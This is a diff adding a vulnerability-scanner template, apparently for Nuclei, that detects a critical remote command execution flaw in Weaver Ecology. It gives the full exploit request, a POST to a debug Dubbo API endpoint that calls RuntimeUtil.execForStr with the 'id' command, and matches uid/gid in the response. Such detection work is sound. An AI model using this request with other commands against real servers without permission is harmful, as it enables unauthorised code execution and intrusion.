@@ -1,0 +1,41 @@
+id: ecology-execforstr-rce
+name: Weaver Ecology ExecForStr Remote Command Execution
+author: DhiyaneshDk
+severity: critical
+description: Weaver Ecology exposes a debug API endpoint that allows invocation of `cn.hutool.core.util.RuntimeUtil.execForStr`, resulting in remote command execution. Successful exploitation allows an attacker to execute arbitrary operating system commands on the target server.
+tags:
+- weaver
+- ecology
+- rce
+- dubbo
+- hutool
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /papi/esearch/data/devops/dubboApi/debug/method?interfaceName=cn.hutool.core.util.RuntimeUtil&methodName=execForStr HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    [["id"]]'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:uid=([0-9(a-z) ]+)gid=([0-9(a-z) ]+))
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/json")
+  - type: status
+    status:
+    - 200
+  extractors:
+  - type: regex
+    group: 0
+    regex:
+    - (?-ms:((u|g)id|groups)=[^\r\n"]+)
